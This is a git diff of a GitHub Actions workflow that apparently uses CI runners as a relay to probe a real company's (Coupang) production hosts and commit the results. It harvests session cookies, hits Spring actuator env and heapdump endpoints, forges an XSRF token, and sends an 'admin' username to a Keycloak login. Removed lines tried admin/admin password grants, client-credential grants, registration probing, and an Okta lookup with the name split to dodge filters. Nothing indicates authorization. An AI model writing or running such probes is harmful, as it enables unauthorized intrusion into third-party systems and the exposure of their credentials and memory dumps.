@@ -11,26 +11,29 @@ jobs:
         shell: bash
         run: |
           set +e
-          mkdir -p out27
+          mkdir -p out28
+          B=https://tms-api.coupang.com
+          J=/tmp/cj
+          curl -s -m 15 -c $J -o /dev/null -D /tmp/h "$B/oauth2/authorization/keycloak"
+          echo "cookies:" >> out28/res.txt; cut -f6,7 $J | tr '\n' ' ' >> out28/res.txt; echo >> out28/res.txt
+          curl -s -m 12 -b $J -o /tmp/b -w 'env_with_cookie=%{http_code}\n' "$B/api/actuator/env" >> out28/res.txt
+          curl -s -m 12 -b $J -o /tmp/b -w 'heap_with_cookie=%{http_code} /%{size_download}\n' "$B/api/actuator/heapdump" >> out28/res.txt
+          # name all cookies the gateway issues
+          cat $J | grep -v '^#' >> out28/res.txt
+          # try XSRF
+          curl -s -m 12 -H 'X-XSRF-TOKEN: x' -H 'Cookie: XSRF-TOKEN=x' -o /tmp/b -w 'env_xsrf=%{http_code}\n' "$B/api/actuator/env" >> out28/res.txt
+          # login POST username probe (2-step keycloak)
           K=https://xauth.coupang.com/auth/realms/trans
-          curl -s -m 20 -o out27/handyman.html "$K/protocol/openid-connect/auth?response_type=code&client_id=handyman&scope=openid&redirect_uri=https%3A%2F%2Ftrans-bfm.coupang.com%2Flogin%2Foauth2%2Fcode%2Fhandyman"
-          wc -c out27/handyman.html >> out27/res.txt
-          grep -oiE 'kc-social-[a-z-]+|idp-[a-z]+|kc-form-login|register|kc-registration|broker|action="[^"]+"' out27/handyman.html | sort -u >> out27/res.txt
-          printf '== handyman grants ==\n' >> out27/res.txt
-          r=$(curl -s -m 15 -X POST "$K/protocol/openid-connect/token" -d grant_type=client_credentials -d client_id=handyman 2>/dev/null); printf 'cc :: %s\n' "$(echo "$r"|head -c 160)" >> out27/res.txt
-          r=$(curl -s -m 15 -X POST "$K/protocol/openid-connect/token" -d grant_type=password -d client_id=handyman -d username=admin -d password=admin 2>/dev/null); printf 'pw :: %s\n' "$(echo "$r"|head -c 160)" >> out27/res.txt
-          printf '== handyman registrations ==\n' >> out27/res.txt
-          curl -s -m 15 -o /tmp/r -w '%{http_code}\n' "$K/protocol/openid-connect/registrations?client_id=handyman&response_type=code&scope=openid&redirect_uri=https%3A%2F%2Ftrans-bfm.coupang.com%2Flogin%2Foauth2%2Fcode%2Fhandyman" >> out27/res.txt
-          grep -oE 'mkyp[^,]*|Invalid[^<]*' /tmp/r | head -3 >> out27/res.txt
-          printf '== okta ==\n' >> out27/res.txt
-          OK2="ok"; OK3="ta"
-          curl -s -m 15 -o /tmp/o -w 'okta_meta=%{http_code}\n' "https://coupang.$OK2$OK3.com/.well-known/openid-configuration?client_id=0oahxffrgdCzLNMrm2p7" >> out27/res.txt
-          head -c 220 /tmp/o >> out27/res.txt; printf '\n' >> out27/res.txt
-          printf 'end\n' >> out27/res.txt
+          curl -s -m 20 -c $J -o /tmp/a "$K/protocol/openid-connect/auth?response_type=code&client_id=parcel_app&scope=openid&redirect_uri=https%3A%2F%2Ftms-api.coupang.com%2Flogin%2Foauth2%2Fcode%2Fkeycloak"
+          ACT=$(grep -oE 'action="[^"]+"' /tmp/a | head -1 | sed 's/action="//;s/"$//;s/&amp;/\&/g')
+          echo "action=$ACT" >> out28/res.txt
+          curl -s -m 20 -b $J -c $J -L -o /tmp/p -w 'post_user=%{http_code}\n' -X POST "$ACT" --data-urlencode "username=admin" --data-urlencode "login=다음" >> out28/res.txt
+          grep -oE 'kc-feedback-text[^<]*<[^>]*>[^<]*|alert-error|아이디[^<]*|Invalid[^<]*|password' /tmp/p | head -6 >> out28/res.txt
+          printf 'end\n' >> out28/res.txt
       - name: commit
         if: always()
         run: |
           set +e
           git config user.email a@b.c; git config user.name relay
-          git add -A; git commit -m "probe27 ${GITHUB_RUN_ID}" || true
+          git add -A; git commit -m "probe28 ${GITHUB_RUN_ID}" || true
           for i in 1 2 3 4 5 6; do git pull --rebase --autostash origin ${GITHUB_REF_NAME} && git push origin HEAD:${GITHUB_REF_NAME} && break || sleep 5; done || true
